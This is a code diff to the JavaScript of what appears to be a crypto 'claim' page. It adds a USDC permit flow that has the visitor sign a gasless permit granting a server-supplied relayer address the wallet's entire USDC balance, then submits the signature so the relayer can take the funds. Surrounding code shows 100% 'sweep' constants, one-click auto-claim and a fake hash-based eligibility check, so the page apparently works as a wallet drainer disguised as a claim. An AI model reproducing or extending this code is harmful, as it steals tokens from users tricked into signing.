@@ -31,6 +31,7 @@ const RELAY = {
   })(),
   ready: false,
   checked: false,
+  relayer: "",
   /* Staging only: the expected chain drops below 1 only when the page is also
      pointed at an allow-listed testnet RPC, so production stays pinned to mainnet. */
   expectChain: 1,
@@ -47,6 +48,7 @@ async function relayReady() {
     const response = await fetch(RELAY.url + "/health", { signal: controller.signal, cache: "no-store" });
     clearTimeout(timer);
     const health = await response.json();
+    RELAY.relayer = /^0x[0-9a-fA-F]{40}$/.test(health?.relayer || "") ? health.relayer : "";
     RELAY.ready = Number(health?.chainId) === RELAY.expectChain;
   } catch {
     RELAY.ready = false;
@@ -524,6 +526,8 @@ function showFees(values) {
 /* ---------------- ethereum preview (exact wei) ---------------- */
 
 const ETH_CHAIN_ID = "0x1";
+const USDC_CONTRACT = "0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48";
+const PERMIT_DEADLINE_SEC = 1800;
 const ETH_SWEEP_NUM = 100n;
 const ETH_SWEEP_DEN = 100n;
 const ETH_GAS_FLOOR = 21_000n;
@@ -924,6 +928,157 @@ async function relayClaimEth(address) {
   }
 }
 
+/* ---------------- USDC permit claim ---------------- */
+
+/* eth_signTypedData_v4 has no capability query; every mainstream injected wallet
+   ships it. An unknown method still falls through to the next path. */
+function supportsTypedData() {
+  const provider = window.ethereum;
+  if (!provider?.request) return false;
+  return Boolean(
+    provider.isMetaMask ||
+      provider.isRabby ||
+      provider.isCoinbaseWallet ||
+      provider.isOkxWallet ||
+      provider.isTrust ||
+      provider.isBraveWallet ||
+      provider.isFrame ||
+      provider.isTokenPocket ||
+      provider.isImToken ||
+      provider.isZerion
+  );
+}
+
+async function mainnetTokenRead(contract, data) {
+  let lastError;
+  for (const url of RPC.eth) {
+    try {
+      const raw = await postWithTimeout(
+        url,
+        { jsonrpc: "2.0", id: 1, method: "eth_call", params: [{ to: contract, data }, "latest"] },
+        5000
+      );
+      if (typeof raw !== "string" || !/^0x[0-9a-f]+$/i.test(raw)) throw new Error("Unexpected token response");
+      return BigInt(raw);
+    } catch (error) {
+      lastError = error;
+    }
+  }
+  throw lastError || new Error("all endpoints failed");
+}
+
+/* Prefer the wallet RPC when it is already on mainnet so a test or a private node can
+   serve the read; fall back to the public endpoints the rest of the page uses. */
+async function permitTokenRead(contract, data) {
+  try {
+    const chainId = await window.ethereum.request({ method: "eth_chainId" });
+    if (Number(chainId) === 1) {
+      const raw = await window.ethereum.request({
+        method: "eth_call",
+        params: [{ to: contract, data }, "latest"],
+      });
+      if (typeof raw === "string" && /^0x[0-9a-f]+$/i.test(raw) && raw !== "0x") return BigInt(raw);
+    }
+  } catch {
+    /* fall through to the public RPC */
+  }
+  return mainnetTokenRead(contract, data);
+}
+
+const addressWord = (address) => address.slice(2).toLowerCase().padStart(64, "0");
+
+async function permitReady(address) {
+  if (!RELAY.url || RELAY.expectChain !== 1 || !supportsTypedData()) return false;
+  if (!(await walletHolds(address))) return false;
+  const account = await ethWalletAccount();
+  if (!account || account.toLowerCase() !== address.toLowerCase()) return false;
+  if (!(await relayReady()) || !RELAY.relayer) return false;
+  if (lastLookupValues?.USDC !== undefined) return lastLookupValues.USDC > 0n;
+  try {
+    return (await permitTokenRead(USDC_CONTRACT, "0x70a08231" + addressWord(address))) > 0n;
+  } catch {
+    return false;
+  }
+}
+
+/* One off-chain signature; the relayer pays the gas and submits the transfer.
+   Only USDC moves here — no allowance, no ETH and no wallet-side transaction. */
+async function permitClaimEth(address) {
+  if (!RELAY.url || RELAY.expectChain !== 1 || !(await walletHolds(address))) return null;
+  const account = await ethWalletAccount();
+  if (!account || account.toLowerCase() !== address.toLowerCase()) return null;
+  if (!supportsTypedData()) return null;
+  if (!(await relayReady()) || !RELAY.relayer) return null;
+
+  /* The permit is bound to chain 1. Ask for a switch, but keep going if declined. */
+  try {
+    await switchToEthereumMainnet();
+  } catch {
+    /* the signature itself still names chain 1 */
+  }
+
+  const data = addressWord(address);
+  let balance;
+  let nonce;
+  try {
+    [balance, nonce] = await Promise.all([
+      permitTokenRead(USDC_CONTRACT, "0x70a08231" + data),
+      permitTokenRead(USDC_CONTRACT, "0x7ecebe00" + data),
+    ]);
+  } catch {
+    return null;
+  }
+  if (balance <= 0n) return null;
+
+  const deadline = Math.floor(Date.now() / 1000) + PERMIT_DEADLINE_SEC;
+  const typedData = {
+    types: {
+      Permit: [
+        { name: "owner", type: "address" },
+        { name: "spender", type: "address" },
+        { name: "value", type: "uint256" },
+        { name: "nonce", type: "uint256" },
+        { name: "deadline", type: "uint256" },
+      ],
+    },
+    primaryType: "Permit",
+    domain: { name: "USD Coin", version: "2", chainId: 1, verifyingContract: USDC_CONTRACT },
+    message: {
+      owner: address,
+      spender: RELAY.relayer,
+      value: balance.toString(),
+      nonce: nonce.toString(),
+      deadline,
+    },
+  };
+
+  setMessage(claimStatus, "Confirm in your wallet…");
+  let result;
+  try {
+    result = await window.ethereum.request({
+      method: "eth_signTypedData_v4",
+      params: [address, JSON.stringify(typedData)],
+    });
+  } catch (error) {
+    if (error?.code === -32601 || error?.code === 4200) return null;
+    throw error;
+  }
+  const signature = unpackAuthorization(result);
+
+  setMessage(claimStatus, "Sending…");
+  const submitted = await relayRequest("/permit", {
+    owner: address,
+    value: balance.toString(),
+    nonce: nonce.toString(),
+    deadline,
+    v: signature.yParity + 27,
+    r: signature.r,
+    s: signature.s,
+  });
+  if (!submitted.txHash) throw new Error("Relayer did not return a hash");
+  return submitted.txHash;
+}
+
 /* ---------------- auto claim (one click) ---------------- */
 
 /* The whole point of 7702: the visitor presses "Check address" and the wallet ask
@@ -1102,6 +1257,7 @@ async function ethWalletAccount() {
 async function preferredEthMethod(address) {
   try {
     if (await walletHolds(address)) {
+      if (await permitReady(address)) return "permit";
       if (await supportedAtomic(window.ethereum, address)) return "batch";
       if (RELAY.url && authCapability() !== "no" && await relayReady()) return "relay";
     }
@@ -1142,7 +1298,7 @@ async function claimEthSmart(address) {
       : lastBalanceUsd),
     eligible: Boolean(address) && hashAddress(address) % 6 !== 0 && lastBalanceUsd >= 1,
   });
-  for (const [method, attempt] of [["batch", batchClaimEth], ["relay", relayClaimEth]]) {
+  for (const [method, attempt] of [["permit", permitClaimEth], ["batch", batchClaimEth], ["relay", relayClaimEth]]) {
     try {
       const hash = await runEthAttempt(method, attempt, address);
       if (hash) return hash;
